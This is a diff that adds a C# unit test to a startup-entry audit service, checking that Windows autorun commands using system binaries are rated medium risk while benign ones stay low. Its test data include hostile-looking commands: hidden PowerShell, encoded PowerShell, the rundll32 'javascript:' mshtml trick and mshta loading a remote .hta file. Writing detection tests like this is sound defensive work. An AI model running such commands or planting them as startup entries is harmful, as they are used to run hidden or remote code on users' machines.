@@ -197,4 +197,23 @@ public class StartupAuditServiceTests
         report.Items.Should().NotBeNull();
         report.HealthScore.Should().BeInRange(0, 100);
     }
+
+    [Theory]
+    [InlineData(@"C:\Windows\System32\cmd.exe /c powershell -w hidden", "BadCmd", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -enc SQBFAFgA", "BadPS", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Windows\System32\rundll32.exe javascript:""\..\mshtml,RunHTMLApplication""", "BadRundll", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Windows\System32\mshta.exe http://example.com/p.hta", "BadMshta", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Windows\System32\SecurityHealthSystray.exe", "SecurityHealth", StartupRiskHint.Low)]
+    [InlineData(@"C:\Windows\System32\rundll32.exe shell32.dll,Control_RunDLL hotplug.dll", "HotPlug", StartupRiskHint.Low)]
+    [InlineData(@"C:\Windows\System32\cmd.exe /cecho pwned", "CmdNoSpace", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Windows\System32\cmd.exe", "BareCmd", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe Start-Process calc.exe", "PsCmdlet", StartupRiskHint.Medium)]
+    [InlineData(@"C:\Program Files\PowerShell\7\pwsh.exe -Command calc", "UnquotedPwsh", StartupRiskHint.Medium)]
+    public void EvaluateRisk_System32LolBinsAreMedium_WhileBenignSystem32RemainsLow(
+        string command, string name, StartupRiskHint expected)
+    {
+        var (risk, _) = StartupAuditService.EvaluateRisk(name, command, StartupLocationKind.HklmRun);
+
+        risk.Should().Be(expected);
+    }
 }
